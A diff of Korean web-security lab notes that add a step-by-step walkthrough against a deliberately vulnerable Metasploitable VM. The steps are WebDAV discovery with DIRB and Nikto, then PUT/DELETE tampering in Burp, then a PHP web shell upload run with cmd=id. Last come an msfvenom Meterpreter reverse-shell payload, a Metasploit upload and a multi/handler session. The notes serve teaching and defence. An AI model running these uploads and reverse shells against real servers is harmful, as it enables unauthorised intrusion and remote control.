@@ -217,13 +217,44 @@
       - [**디렉터리 리스팅(리스팅)**](#디렉터리-리스팅리스팅)
         - [beebox 소스코드 점검](#beebox-소스코드-점검)
       - [**불필요한 메서드 허용**](#불필요한-메서드-허용)
+        - [1. 취약점 탐색](#1-취약점-탐색)
+- [1. 실습-1](#1-실습-1)
+  - [1-1 취약점 탐색](#1-1-취약점-탐색)
+    - [DIRB를 활용한 웹 서버 디렉터리 및 파일 탐색](#dirb를-활용한-웹-서버-디렉터리-및-파일-탐색)
+    - [Nikto를 활용한 웹 서버 보안 취약점 점검](#nikto를-활용한-웹-서버-보안-취약점-점검)
+    - [WebDAV 디렉터리 접속 및 초기 상태 확인](#webdav-디렉터리-접속-및-초기-상태-확인)
+  - [1-2 취약점을 이용한 공격](#1-2-취약점을-이용한-공격)
+    - [1-2-1 Burp Suite Repeater를 이용한 HTTP 요청 변경](#1-2-1-burp-suite-repeater를-이용한-http-요청-변경)
+      - [1-2-1-1 HTTP 요청 내역 확인](#1-2-1-1-http-요청-내역-확인)
+    - [1-2-1-2 HTTP 요청 변경 (생성)](#1-2-1-2-http-요청-변경-생성)
+    - [1-2-1-3 요청 처리 확인](#1-2-1-3-요청-처리-확인)
+    - [1-2-1-4 HTTP 요청 변경 (삭제)](#1-2-1-4-http-요청-변경-삭제)
+    - [1-2-1-5 요청 처리 확인](#1-2-1-5-요청-처리-확인)
+    - [1-2-2. Burp Suite를 이용한 웹쉘 업로드 하기](#1-2-2-burp-suite를-이용한-웹쉘-업로드-하기)
+      - [1-2-2-1. 웹쉘 업로드를 위한 정보 수집](#1-2-2-1-웹쉘-업로드를-위한-정보-수집)
+      - [1-2-2-2. **WebDAV의 PUT 메서드를 이용한 웹셸 업로드 시도**](#1-2-2-2-webdav의-put-메서드를-이용한-웹셸-업로드-시도)
+      - [1-2-2-3. 웹쉘 업로드 확인](#1-2-2-3-웹쉘-업로드-확인)
+      - [1-2-2-4. 실행](#1-2-2-4-실행)
+- [2. 실습-2: 자동화 실습](#2-실습-2-자동화-실습)
+  - [2-1 MSF 콘솔 실행](#2-1-msf-콘솔-실행)
+  - [2-2 **Metasploit의 HTTP PUT 관련 모듈 검색**](#2-2-metasploit의-http-put-관련-모듈-검색)
+  - [**2-3 Metasploit의 HTTP PUT 모듈 선택**](#2-3-metasploit의-http-put-모듈-선택)
+  - [**2-4 선택한 모듈의 설정 옵션 확인**](#2-4-선택한-모듈의-설정-옵션-확인)
+  - [**2-5 PHP 기반 Meterpreter Reverse Shell Payload 생성**](#2-5-php-기반-meterpreter-reverse-shell-payload-생성)
+  - [**2-5 Reverse Shell Payload 업로드**](#2-5-reverse-shell-payload-업로드)
+    - [2-5-1 MSF 콘솔 모듈 옵션 설정](#2-5-1-msf-콘솔-모듈-옵션-설정)
+    - [2-5-2 **Reverse Shell Payload 업로드**](#2-5-2-reverse-shell-payload-업로드)
+  - [**2-6 핸들러 실행**](#2-6-핸들러-실행)
+    - [2-6-1 MSF 콘솔 추가 오픈](#2-6-1-msf-콘솔-추가-오픈)
+    - [2-6-2 Metasploit의 멀티 핸들러(Multi Handler) 실행](#2-6-2-metasploit의-멀티-핸들러multi-handler-실행)
+    - [2-6-3 Metasploit의 멀티 핸들러(Multi Handler) 옵션 설정](#2-6-3-metasploit의-멀티-핸들러multi-handler-옵션-설정)
+    - [2-6-4 핸들러 실행](#2-6-4-핸들러-실행)
+    - [2-6-5 업로드 된 **Reverse Shell 실행**](#2-6-5-업로드-된-reverse-shell-실행)
+    - [2-6-6 핸들러 상태 변화 모니터](#2-6-6-핸들러-상태-변화-모니터)
       - [**백업 및 임시파일 존재**](#백업-및-임시파일-존재)
       - [**주석 내 중요정보 노출**](#주석-내-중요정보-노출)
       - [**에러 처리 미흡(에러 페이지내 서버 정보 노출 등)**](#에러-처리-미흡에러-페이지내-서버-정보-노출-등)
       - [**구글 해킹**](#구글-해킹)
-      - [**Metasploitable 원격 명령 실행 (RCE)**](#metasploitable-원격-명령-실행-rce)
-      - [자동화 실습](#자동화-실습)
-      - [수동 실습](#수동-실습)
     - [**대응 방안**](#대응-방안-1)
       - [**디렉터리 리스팅 설정 해제**](#디렉터리-리스팅-설정-해제)
       - [**불필요한 메소드 비활성화**](#불필요한-메소드-비활성화)
@@ -231,9 +262,9 @@
       - [**주석 내 중요정보 삭제**](#주석-내-중요정보-삭제)
       - [**에러 페이지 내 중요 정보 삭제 및 에러 발생시 사용자 지정 페이지로 리다이렉션**](#에러-페이지-내-중요-정보-삭제-및-에러-발생시-사용자-지정-페이지로-리다이렉션)
       - [**…**](#)
-- [서버 설정 미흡 취약점](#서버-설정-미흡-취약점)
-- [**부적절한 인증 및 인가**](#부적절한-인증-및-인가)
-  - [**부적절한 인증 및 인가**](#부적절한-인증-및-인가-1)
+        - [서버 설정 미흡 취약점 실습: 비박스 대상](#서버-설정-미흡-취약점-실습-비박스-대상)
+- [🔐 **부적절한 인증 및 인가**](#-부적절한-인증-및-인가)
+  - [**부적절한 인증 및 인가**](#부적절한-인증-및-인가)
     - [**인증(Authentication)과 인가(Authorization)란?**](#인증authentication과-인가authorization란)
     - [**인증과 인가의 차이**](#인증과-인가의-차이)
     - [**부적절한 인증 및 인가 취약점이란?**](#부적절한-인증-및-인가-취약점이란)
@@ -1881,7 +1912,7 @@ Telnet을 이용하여 대상 시스템의 FTP 서비스(TCP 21번 포트)에 �
 telnet 192.168.189.129 6200
 ```
 ![1797474145880](image/application_security/1797474145880.png)
-FTP 로그인 요청 이후 대상 시스템의 TCP 6200번 포트에 대한 연결 상태를 확인한 결과, `Connected to 192.168.38.129.` 메시지가 출력되었다.
+FTP 로그인 요청 이후 대상 시스템의 TCP 6200번 포트에 대한 연결 상태를 확인한 결과, `Connected to 192.168.189.128.` 메시지가 출력되었다.
 
 앞서 `Connection refused`가 발생했던 포트에 정상적으로 TCP 연결이 수립된 것을 통해 백도어가 활성화된 정황을 확인할 수 있다.
 
@@ -2018,20 +2049,20 @@ set LPORT 7777
 ##### Metasploit의 핸들러가 실행되면서 다음과 같은 메시지가 출력된다.
 
 ```
-[*] Started reverse TCP handler on 192.168.38.128:7777
+[*] Started reverse TCP handler on 192.168.189.128:7777
 ```
 
-Kali Linux의 IP 주소 `192.168.38.128`과 TCP `7777`번 포트에서 리버스 TCP 연결 요청을 수신하기 위한 핸들러가 정상적으로 시작되었음을 의미한다.
+Kali Linux의 IP 주소 `192.168.189.128`과 TCP `7777`번 포트에서 리버스 TCP 연결 요청을 수신하기 위한 핸들러가 정상적으로 시작되었음을 의미한다.
 
 현재는 **연결 대기(LISTEN) 상태**이며, 아직 대상 시스템과의 연결이 수립되거나 Meterpreter 세션이 생성된 상태는 아니다.
 
 ##### Metasploit의 핸들러가 실행되면서 다음과 같은 메시지가 출력된다.
 
 ```
-[*] Started reverse TCP handler on 192.168.38.128:7777
+[*] Started reverse TCP handler on 192.168.189.128:7777
 ```
 
-Kali Linux의 IP 주소 `192.168.38.128`과 TCP `7777`번 포트에서 리버스 TCP 연결 요청을 수신하기 위한 핸들러가 정상적으로 시작되었음을 의미한다.
+Kali Linux의 IP 주소 `192.168.189.128`과 TCP `7777`번 포트에서 리버스 TCP 연결 요청을 수신하기 위한 핸들러가 정상적으로 시작되었음을 의미한다.
 
 현재는 **연결 대기(LISTEN) 상태**이며, 아직 대상 시스템과의 연결이 수립되거나 Meterpreter 세션이 생성된 상태는 아니다.
 
@@ -3028,6 +3059,446 @@ Set-Cookie: session_id=abc123          ← 헤더
 
 #### **불필요한 메서드 허용**
 
+> 웹 서버의 디렉터리 구조와 HTTP 메서드의 동작 원리를 이해하고, WebDAV 서비스의 부적절한 접근 제어 및 파일 실행 권한 설정으로 인해 발생할 수 있는 보안 취약점을 이해한다.
+
+| 단계 | 실습 항목 | 주요 학습 내용 |
+| --- | --- | --- |
+| 1 | 웹 디렉터리 정보 분석 | DIRB의 사전 기반 탐색 원리 이해 |
+| 2 | 웹 서버 보안 설정 분석 | Nikto의 보안 점검 결과 및 HTTP 메서드 이해 |
+| 3 | 디렉터리 리스팅 확인 | 웹 서버의 파일 목록 및 서버 정보 노출 확인 |
+| 4 | HTTP 요청 분석 | Burp Suite를 이용한 HTTP 요청과 응답 구조 이해 |
+| 5 | HTTP 메서드 분석 | GET과 PUT 메서드의 기능 및 차이 이해 |
+| 6 | 파일 업로드 취약점 이해 | 부적절한 파일 쓰기 권한으로 인한 보안 위험 분석 |
+| 7 | 웹셸의 동작 원리 이해 | PHP의 외부 입력 처리 및 시스템 명령어 실행 위험 이해 |
+| 8 | 실행 권한 분석 | 웹 서버 프로세스의 실행 계정 및 권한 확인 |
+
+##### 1. 취약점 탐색
+
+# 1. 실습-1
+
+> 웹 서버의 디렉터리 구조와 HTTP 메서드의 동작 원리를 이해하고, WebDAV 서비스의 부적절한 접근 제어 및 파일 실행 권한 설정으로 인해 발생할 수 있는 보안 취약점을 이해한다.
+
+## 1-1 취약점 탐색
+
+### DIRB를 활용한 웹 서버 디렉터리 및 파일 탐색
+
+웹 서버의 디렉터리 및 파일 탐색 원리를 이해하고, HTTP 응답 상태 코드를 통해 웹 리소스의 접근 가능 여부를 파악한다. 이를 통해 불필요한 파일과 디렉터리 노출에 따른 보안 위험을 이해하고, 적절한 접근 제어의 중요성을 학습한다.
+
+> ## 💡 DIRB의 동작 원리
+> DIRB는 **사전 기반(Dictionary-based) 방식으로 HTTP 요청을 전송하고, 웹 서버의 응답을 분석하는 도구이다.**
+> 
+> ### 1. 사전 파일(Wordlist) 로딩
+> 
+> 화면에서 다음 부분을 확인할 수 있다.
+> 
+> ```
+> WORDLIST_FILES: /usr/share/dirb/wordlists/common.txt
+> GENERATED WORDS: 4612
+> ```
+> 
+> `common.txt`는 웹 서버에서 일반적으로 사용하는 파일명과 디렉터리명이 저장된 사전 파일로  4,612개의 후보 단어가 생성되었다. 
+> 
+> ### 2. HTTP 요청 및 응답 분석
+> 
+> 웹 서버는 클라이언트의 HTTP 요청에 대해 처리 결과를 상태 코드와 함께 반환한다
+
+![1797561012129](image/application_security/1797561012129.png)
+- dirb: 사전(wordlist)에 있는 이름들을 하나씩 요청해서, 점검 대상에 숨겨진 디렉터리·파일이 있는지 찾아보는 작업
+- 위에 표시는 웹 서버에서 /dav/라는 디렉터리 경로가 발견되었다는 의미입니다.
+- dav라는 의심되는 경로가 존재한다. WebDAV 기능을 한다. WebDAV는 파일을 업로드, 수정, 삭제를 하는 기능을 지원한다.
+
+메타를 기준으로 WORDLIST_FILES가 있는지 검색해서 페이지가 존재하는지 확인한다.
+- 403: 페이지가 존재하는데 권한이 없다.
+- 404: 페이지가 존재하지 않는다.
+    ```bash
+    + http://192.168.189.129/cgi-bin/ (CODE:403|SIZE:296)                            
+    ==> DIRECTORY: http://192.168.189.129/dav/ 
+    ```
+
+### Nikto를 활용한 웹 서버 보안 취약점 점검
+
+앞서 DIRB를 통해 확인한 웹 디렉터리의 Nikto 점검 결과를 분석하고, 웹 서버의 보안 설정 미흡, 디렉터리 목록 노출, 불필요한 HTTP 메서드 허용 등에 따른 보안 위험과 대응 방안을 이해한다.
+
+**Nikto는 웹 서버의 버전 정보, HTTP 메서드, 보안 헤더 설정, 디렉터리 리스팅 등 다양한 보안 항목을 점검하는 오픈소스 웹 서버 보안 진단 도구이다.**
+
+![1797561419033](image/application_security/1797561419033.png)
+- 경로에 대한 취약점이 존재하는지 검사를 한다.
+- 봐야할 부분
+    ```
+    + OPTIONS: Allowed HTTP Methods: GET, HEAD, POST, OPTIONS, TRACE, DELETE, PROPFIND, PROPPATCH, COPY, MOVE, LOCK, UNLOCK .
+    + HTTP method ('Allow' Header): 'DELETE' may allow clients to remove files on the web server.
+    + HTTP method ('Allow' Header): 'MOVE' may allow clients to change file locations on the web server.
+    + OPTIONS: WebDAV enabled (LOCK COPY PROPPATCH PROPFIND UNLOCK listed as allowed).
+    ```
+    - DELETE, MOVE가 가능하다.
+
+> 💡 실행 결과 
+> 
+> - **Allowed HTTP Methods**<br>
+>     웹 서버에서 허용한다고 응답한 HTTP 메서드 목록을 확인한다.
+>     
+> - **DELETE**<br>
+>     서버에 저장된 파일 및 리소스를 삭제하는 기능을 제공한다.
+>     
+> - **MOVE**<br>
+>     서버에 저장된 파일의 위치 또는 이름을 변경하는 기능을 제공한다.
+>     
+> - **WebDAV enabled**<br>
+>     웹 서버에서 WebDAV 기능이 활성화된 것으로 나타난다. WebDAV는 HTTP 프로토콜을 확장하여 원격에서 파일을 관리할 수 있도록 지원하는 기술이다.
+>     
+> - **Directory indexing found**<br>
+>     디렉터리 리스팅이 허용되어 해당 디렉터리 내부의 파일 및 하위 디렉터리 목록이 노출될 수 있음을 의미한다.
+>     
+> 
+> **보안 유의사항**
+> 
+> WebDAV 기능이 활성화된 상태에서 적절한 인증 및 접근 제어가 적용되지 않으면 비인가 사용자에 의한 파일 업로드, 수정, 삭제 등의 보안 문제가 발생할 수 있다. 따라서 불필요한 WebDAV 기능은 비활성화하고, 필요한 경우 사용자별 접근 권한을 제한하도록 설정한다.
+
+### WebDAV 디렉터리 접속 및 초기 상태 확인
+
+웹 브라우저에서 앞서 확인한 `/dav/` 경로에 접속하여 디렉터리의 초기 상태를 확인한다.
+
+화면에 `Index of /dav`가 출력되며, 디렉터리 리스팅(Directory Listing) 기능이 활성화되어 있음을 확인할 수 있다.
+
+현재는 상위 디렉터리로 이동하는 `Parent Directory` 항목만 표시되며, 별도의 파일이나 하위 디렉터리는 목록에 나타나지 않는다.
+
+![1797561565555](image/application_security/1797561565555.png)
+- `http://192.168.189.129/dav/` 접속
+
+## 1-2 취약점을 이용한 공격
+
+### 1-2-1 Burp Suite Repeater를 이용한 HTTP 요청 변경
+
+#### 1-2-1-1 HTTP 요청 내역 확인
+
+Burp Suite의 **Proxy → HTTP history** 화면에서 웹 브라우저를 통해 `/dav/` 디렉터리에 접속했을 때 발생한 HTTP 요청을 확인한 후 **Send to Repeater를 생성** 
+
+ **Send to Repeater**는 선택한 HTTP 요청을 Repeater로 전달하는 기능이다.
+
+![1797561845764](image/application_security/1797561845764.png)
+- dav 요청 확인
+- 요청 변조: Request > 우클릭 > Send to Repeater
+
+![1797566664967](image/application_security/1797566664967.png)
+- Repeater 탭으로 이동
+    - Repeater 역할: 반복적으로 요청을 보낼 수 있다.
+
+### 1-2-1-2 HTTP 요청 변경 (생성)
+
+GET 메서드는 서버의 리소스를 조회하기 위해 사용하며, PUT 메서드는 리소스를 생성하거나 대체하기 위해 사용한다. 
+
+변경 후 Send 버튼을 눌러 요청을 처리 한다.
+
+![1797566787566](image/application_security/1797566787566.png)
+- GET요청을 PUT 으로 변경: PUT /dav/a.txt > Send
+    - PUT이 해주는 역할: 자원 생성
+    - 바디에 TEST TXT DATA 입력
+
+### 1-2-1-3 요청 처리 확인
+
+PUT 메서드에 의해서 파일이 생성 되었는지 확인 한다.
+
+아래와 같이 정상적으로 파일이 생성 된 것을 확인 할 수 있다.
+
+![1797566851563](image/application_security/1797566851563.png)
+- /dav/a.txt에 파일 생성 확인
+
+### 1-2-1-4 HTTP 요청 변경 (삭제)
+
+아래와 같이 DELETE 메서드를 사용해서 위에서 생성한 a.txt 파일을 삭제한다.
+
+![1797566890031](image/application_security/1797566890031.png)
+- a.txt 삭제하기: `DELETE /dav/a.txt`
+
+### 1-2-1-5 요청 처리 확인
+
+요청이 처리 되었는지 확인 한다.
+
+![1797566908761](image/application_security/1797566908761.png)
+- a.txt 삭제확인
+
+### 1-2-2. Burp Suite를 이용한 웹쉘 업로드 하기
+
+#### 1-2-2-1. 웹쉘 업로드를 위한 정보 수집
+
+Wappalyzer를 이용하여 정보를 수집 한다. 
+
+아래와 같이 PHP인 것을 확인 할 수 있다.
+![1797688301424](image/application_security/1797688301424.png)
+
+#### 1-2-2-2. **WebDAV의 PUT 메서드를 이용한 웹셸 업로드 시도**
+
+Burp Suite의 Repeater를 통해 PHP 기반의 웹셸(Web Shell) 코드가 포함된 HTTP PUT 요청과 서버의 응답을 확인한다.
+
+> **PHP 웹셸 코드 분석**
+> 
+> | 구성 요소 | 설명 |
+> | --- | --- |
+> | `<?php` | PHP 스크립트의 시작을 의미한다. |
+> | `system()` | 운영체제 명령어를 실행하고 결과를 출력하는 PHP 내장 함수이다. |
+> | `$_GET` | URL의 쿼리 문자열을 통해 전달받은 데이터를 저장하는 슈퍼 글로벌 배열이다. |
+> | `['cmd']` | 배열에서 `cmd`라는 키에 해당하는 값을 참조한다. |
+> | `;` | PHP 명령문의 종료를 의미한다. |
+> | `?>` | PHP 스크립트의 종료를 의미한다. |
+
+#### 1-2-2-3. 웹쉘 업로드 확인
+
+![1797562680040](image/application_security/1797562680040.png)
+- webshell 업로드하기
+
+#### 1-2-2-4. 실행
+
+아래 webshell.php 파일을 클릭 해서 실행합니다.
+
+![1797688497146](image/application_security/1797688497146.png)
+
+- 웹셸 접속: 브라우저에서 업로드한 경로로 접속한다.
+    - `http://192.168.189.129/dav/webshell.php`
+    - 텍스트 파일과 달리 접속하면 **서버가 PHP 코드를 실행**한다.
+
+아래의 화면에서는 PHP 코드가 외부 입력값을 운영체제 명령어로 처리하면서 실행 결과가 웹 브라우저에 출력이 된다. 
+
+![1797562705574](image/application_security/1797562705574.png)
+- 명령 실행: `cmd` 파라미터에 명령어를 넣어 전달한다.
+    - `http://192.168.189.129/dav/webshell.php?cmd=id`
+    - `cmd`에 넣은 명령어가 **대상 서버에서 실행**되고, 결과가 브라우저에 출력된다.
+    - `id`, `ls`, `cat /etc/passwd` 등으로 서버 내부 정보를 확인할 수 있다.
+
+# 2. 실습-2: 자동화 실습
+
+실습-1에서 진행 했던 내용을 MSF에서 자동화로 진행한다. 
+
+실습-1의 취약점 탐색 단계는 동일
+
+## 2-1 MSF 콘솔 실행
+
+kali linux 터미널에서 다음과 같이 실행한다.
+
+![1797568469343](image/application_security/1797568469343.png)
+- metasploitable 실행: sudo msfconsole -q
+
+## 2-2 **Metasploit의 HTTP PUT 관련 모듈 검색**
+
+앞서 Burp Suite를 이용하여 수동으로 분석한 HTTP PUT 메서드와 관련된 기능을 Metasploit Framework에서 제공하는지 확인하기 위한 과정
+
+```bash
+search http_put 
+```
+
+![1797568529588](image/application_security/1797568529588.png)
+
+## **2-3 Metasploit의 HTTP PUT 모듈 선택**
+
+앞서 검색한 모듈 목록에서 인덱스 번호가 0번인 모듈을 선택
+
+```bash
+use 0
+```
+
+![1797568568422](image/application_security/1797568568422.png)
+- 0번 사용
+- 명확하게 얘기하면 exploit이 있어야 공격 모듈인데, 앞에 scanner라고 써있다.
+
+## **2-4 선택한 모듈의 설정 옵션 확인**
+
+`show options`는 현재 선택된 모듈의 설정 항목과 기본값, 필수 설정 여부 및 각 항목의 설명을 확인하기 위한 명령어이다.
+
+```bash
+show options
+```
+
+![1797568673692](image/application_security/1797568673692.png)
+- 모듈이 어떤 것을 원하는지 옵션을 봐야 한다.
+- 채워야 할 값
+    - PATH(공격할 경로): `/dav`, 
+    - RHOSTS(공격할 대상): metasploitable
+
+> #### 1. 주요 설정 항목
+> 
+> | 옵션 | 설명 |
+> | --- | --- |
+> | ACTION | 수행할 작업의 유형 |
+> | FILEDATA | 파일에 포함되는 데이터 |
+> | FILENAME | 파일 이름 |
+> | PATH | 웹 서버의 리소스 경로 |
+> | Proxies | 프록시 서버 관련 설정 |
+> | RHOSTS | 원격 호스트 정보 |
+> | RPORT | 원격 서비스의 TCP 포트 번호 |
+> | SSL | SSL/TLS 암호화 통신 사용 여부 |
+> | THREADS | 동시에 동작하는 스레드 수 |
+> | VHOST | HTTP 가상 호스트 정보 |
+> 
+> #### 2. 필수 설정 여부 확인
+> 
+> - **yes** — 모듈 동작에 필요한 필수 설정 항목이다.
+> - **no** — 필요에 따라 적용하는 선택 설정 항목이다
+
+![1797568837134](image/application_security/1797568837134.png)
+- 파일이 정상적으로 업로드 되었다.
+
+![1797568878844](image/application_security/1797568878844.png)
+- `http://192.168.189.129/dav/` 주소에 들어가면 `msf_http_put_test.txt` 파일이 업로드가 되었다.
+
+## **2-5 PHP 기반 Meterpreter Reverse Shell Payload 생성**
+
+**💡 Reverse Shell Payload란?**
+
+**Reverse Shell Payload**는 대상 시스템에서 실행되면 외부 시스템으로 먼저 네트워크 연결을 요청하여 원격으로 명령을 수행할 수 있도록 하는 코드이다.
+
+
+현재 MSF콘솔이 실행 중인 터미널을 유지 한 상태로 새로운 터미널을 추가 오픈 한다. 첫 번째 Tab의 제목을 MSF console로 수정하여 구분 할 수 있게 한다. 
+
+새로운 탭에서 실행: file → New Tab
+
+`새로운 터미널(두 번째 탭)에서 아래와 같이 msfvenom`을 이용하여 PHP 환경에서 동작하는 Meterpreter **Reverse Shell Payload**를 생성
+
+```bash
+sudo msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.189.128 LPORT=8888 -f raw > reverse_shell.php
+```
+- `sudo`: 관리자 권한(Superuser Do)으로 실행한다. msfvenom 자체에 꼭 필요한 권한은 아니고, 환경에 따라 설치 경로 접근 권한 때문에 붙이는 경우가 많다.
+- `msfvenom`: Metasploit Framework에 포함된 페이로드 생성 도구이다. 실행되면 공격자에게 접속을 걸어오거나 명령을 실행하게 만드는 파일을 원하는 언어·형식으로 생성한다.
+- `-p php/meterpreter/reverse_tcp`: `-p`는 payload(페이로드) 지정 옵션이다. `php/meterpreter/reverse_tcp`는 PHP로 작성된, TCP로 역방향(reverse) 접속을 거는 Meterpreter 세션용 코드이다.
+    - `php`: 생성 언어·대상 실행 환경이다.
+    - `meterpreter`: Metasploit의 고급 셸로, 단순 명령 실행 이상의 기능을 제공한다.
+    - `reverse_tcp`: 대상 서버가 공격자(칼리) 쪽으로 먼저 접속을 거는 방식이다.
+- `LHOST`: 접속을 받을 공격자(칼리) 쪽 IP 주소이다.
+- `LPORT`: 공격자가 연결을 대기할 포트 번호이다.
+- `-f raw`: 별도 인코딩 없이 순수 PHP 코드 형태로 출력한다.
+- `> reverse_shell.php`: 생성한 결과를 해당 파일로 저장한다.
+
+앞서 사용한 웹셸은 명령을 실행할 때마다 HTTP 요청을 전송해야 하는 반면, **Reverse Shell** 은 TCP 연결을 통해 지속적인 원격 세션을 유지할 수 있다.
+
+![1797691855715](image/application_security/1797691855715.png)
+- reverse_tcp니까 metasploitable에서 실행해서 kali로 연결하는 것이다. 그래서 LHOST에 kali의 ip 주소가 들어간다.
+
+![1797692788701](image/application_security/1797692788701.png)
+- 파일 내용 확인
+
+## **2-5 Reverse Shell Payload 업로드**
+
+### 2-5-1 MSF 콘솔 모듈 옵션 설정
+
+```bash
+set PATH /dav
+set RHOST 192.168.189.128
+set FILEDATA file:///home/kali/reverse_shell.php  **-> Reverse Shell Payload 파일 위치**
+set FILENAME reverse_shell.php
+```
+
+- metasploit으로 업로드하기
+    - 첫 번째 탭으로 이동
+
+![1797569337326](image/application_security/1797569337326.png)
+- 옵션 확인
+
+![1797692164302](image/application_security/1797692164302.png)
+- reverse_shell.php 생성 경로 확인
+
+![1797569499295](image/application_security/1797569499295.png)
+- 파일 데이터 지정
+
+![1797569549527](image/application_security/1797569549527.png)
+- 파일 이름 지정
+
+![1797692556215](image/application_security/1797692556215.png)
+- 옵션 설정 확인 > 공격 준비 완료
+
+### 2-5-2 **Reverse Shell Payload 업로드**
+
+```bash
+exploit
+```
+
+![1797569650180](image/application_security/1797569650180.png)
+- 파이어폭스 브라우저에서 192.168.189.128/dav로 접속 해서 아래 파일이 업로드 되었는지 확인한다.
+
+![1797569693822](image/application_security/1797569693822.png)
+- 해당 파일을 클릭 하면 아래와 같이 코드가 실행이 된다.
+- `reverse_shell.php`는 접속되면 칼리 쪽으로 TCP 연결을 거는 동작만 하고, 브라우저에 출력할 화면(HTML)은 없다. 그래서 접속해도 `/*` 같은 PHP 주석 흔적 정도만 보이고 화면은 비어 있다.
+- 코드는 실행됐지만, 그 연결을 받아줄 프로그램(핸들러)이 칼리에서 미리 켜져 있지 않으면 연결이 거부되고 끝난다. 결과가 브라우저가 아니라 핸들러 쪽에 나타나는 구조이다.
+- 그래서 이 파일에 접속하기 전에 칼리에서 핸들러를 먼저 실행해 포트를 열어 놓아야 한다.
+
+## **2-6 핸들러 실행**
+
+### 2-6-1 MSF 콘솔 추가 오픈
+
+실행 중인 터미널에서 새로운 탭을 오픈 한 후 MSF 콘솔을 실행 한다.
+
+(현재 총 3개의 터미널이 TAP이 오픈 되어 있음)
+
+```bash
+sudo msfconsole -q
+```
+
+### 2-6-2 Metasploit의 멀티 핸들러(Multi Handler) 실행
+
+`exploit/multi/handler`는 Metasploit Framework에서 다양한 페이로드의 네트워크 연결과 원격 세션을 관리하는 모듈이다.
+
+> **💡 핸들러(Handler)란?**
+> 
+> 페이로드와의 통신을 처리하고 원격 세션을 관리하는 역할을 수행하는 구성 요소이다. 리버스 셸의 통신 구조를 설명할 때 페이로드와 함께 등장하는 개념이다
+
+```bash
+use exploit/multi/handler
+```
+
+![1797691209224](image/application_security/1797691209224.png)
+
+### 2-6-3 Metasploit의 멀티 핸들러(Multi Handler) 옵션 설정
+
+```bash
+set payload php/meterpreter/reverse_tcp
+set LHOST 192.168.189.128
+set LPORT 8888
+```
+
+![1797691298200](image/application_security/1797691298200.png)
+
+### 2-6-4 핸들러 실행
+
+```bash
+exploit
+```
+![1797691330425](image/application_security/1797691330425.png)
+- 핸들러 실행하면 8888포트 열어놓고 기다림 > 실행하는 순간 웹 셸 연결
+
+### 2-6-5 업로드 된 **Reverse Shell 실행**
+
+브라우저에서 아래 파일을 클릭해서 **Reverse Shell을 실행 한다.**
+
+### 2-6-6 핸들러 상태 변화 모니터
+
+**Reverse Shell이 실행 되는 순간 아래와 같이 핸들러의 상태가 연결로 바뀐다.**
+
+![1797693090282](image/application_security/1797693090282.png)
+
+> ## 참고 : **Reverse Shell** 연결 구조 및 동작 원리
+> 
+> ![1797691489220](image/application_security/1797691489220.png)
+> 
+> ### 주요 구성 요소
+> 
+> | 구성 요소 | 역할 |
+> | --- | --- |
+> | Payload(페이로드) | 대상 시스템에서 실행되는 코드 |
+> | Handler(핸들러) | 외부에서 들어오는 연결을 수신하고 세션을 관리하는 구성 요소 |
+> | Reverse TCP | 대상 시스템에서 먼저 TCP 연결을 요청하는 통신 방식 |
+> | Meterpreter | 원격 시스템과의 상호작용을 지원하는 세션 환경 |
+> | Session(세션) | 두 시스템 간에 형성된 논리적인 통신 연결 |
+> 
+> ### 동작 원리
+> 
+> 리버스 셸은 대상 시스템에서 실행되는 **페이로드(Payload)**와 외부 시스템에서 연결을 처리하는 **핸들러(Handler)**로 구성된다.
+> 
+> 대상 시스템에서 시작된 역방향 TCP 연결을 기반으로 Meterpreter 세션이 형성되면 두 시스템 간의 양방향 통신이 가능해진다.
+
+**왜 핸들러가 필요한가**
+
+- webshellbyij.php는 리버스 셸이다. 실행되면 대상 서버가 거꾸로 칼리에게 접속을 걸어온다.
+- 그 걸려오는 연결을 받아줄 쪽(칼리)이 있어야 한다. 그게 핸들러다. 핸들러 = "들어오는 연결을 기다렸다가 받아서 셸 세션을 열어주는 대기 프로그램".
+- 핸들러가 없으면 대상이 접속하려 해도 받는 곳이 없어서 연결이 그냥 끊긴다 (connection refused).
+
+
 #### **백업 및 임시파일 존재**
 
 > A5: Old, Backup & Unreferenced Files
@@ -3045,133 +3516,6 @@ html 페이지 > 우클릭 > View Page Source
 ![1797560757248](image/application_security/1797560757248.png)
 
 #### **구글 해킹**
-
-#### **Metasploitable 원격 명령 실행 (RCE)**
-
-![1797561012129](image/application_security/1797561012129.png)
-- 점검하는 대상의 숨겨진 dir이 있는지 찾아보는 작업
-
-메타를 기준으로 WORDLIST_FILES가 있는지 검색해서 페이지가 존재하는지 확인한다.
-- 403: 페이지가 존재하는데 권한이 없다.
-- 404: 페이지가 존재하지 않는다.
-    ```bash
-    + http://192.168.189.129/cgi-bin/ (CODE:403|SIZE:296)                            
-    ==> DIRECTORY: http://192.168.189.129/dav/ 
-    ```
-
-dav라는 의심되는 경로가 존재한다. WebDAV 기능을 한다. WebDAV는 파일을 업로드, 수정, 삭제를 하는 기능을 지원한다.
-
-![1797561419033](image/application_security/1797561419033.png)
-- 경로에 대한 취약점이 존재하는지 검사를 한다.
-- 봐야할 부분
-    ```
-    + OPTIONS: Allowed HTTP Methods: GET, HEAD, POST, OPTIONS, TRACE, DELETE, PROPFIND, PROPPATCH, COPY, MOVE, LOCK, UNLOCK .
-    + HTTP method ('Allow' Header): 'DELETE' may allow clients to remove files on the web server.
-    + HTTP method ('Allow' Header): 'MOVE' may allow clients to change file locations on the web server.
-    + OPTIONS: WebDAV enabled (LOCK COPY PROPPATCH PROPFIND UNLOCK listed as allowed).
-    ```
-    - DELETE, MOVE가 가능하다.
-
-![1797561565555](image/application_security/1797561565555.png)
-- `http://192.168.189.129/dav/` 접속
-
-![1797561824784](image/application_security/1797561824784.png)
-- dav 요청 확인
-
-![1797561845764](image/application_security/1797561845764.png)
-- 요청 변조: Request > 우클릭 > Send to Repeater
-
-![1797566664967](image/application_security/1797566664967.png)
-- Repeater 탭으로 이동
-    - Repeater 역할: 반복적으로 요청을 보낼 수 있다.
-
-![1797566787566](image/application_security/1797566787566.png)
-- GET요청을 PUT 으로 변경: PUT /dav/a.txt > Send
-    - PUT이 해주는 역할: 자원 생성
-    - 바디에 TEST TXT DATA 입력
-
-![1797566851563](image/application_security/1797566851563.png)
-- /dav/a.txt에 파일 생성 확인
-
-![1797566890031](image/application_security/1797566890031.png)
-- a.txt 삭제하기: `DELETE /dav/a.txt`
-
-![1797566908761](image/application_security/1797566908761.png)
-- a.txt 삭제확인
-
-![1797562680040](image/application_security/1797562680040.png)
-- webshell 업로드하기
-
-- 웹셸 접속: 브라우저에서 업로드한 경로로 접속한다.
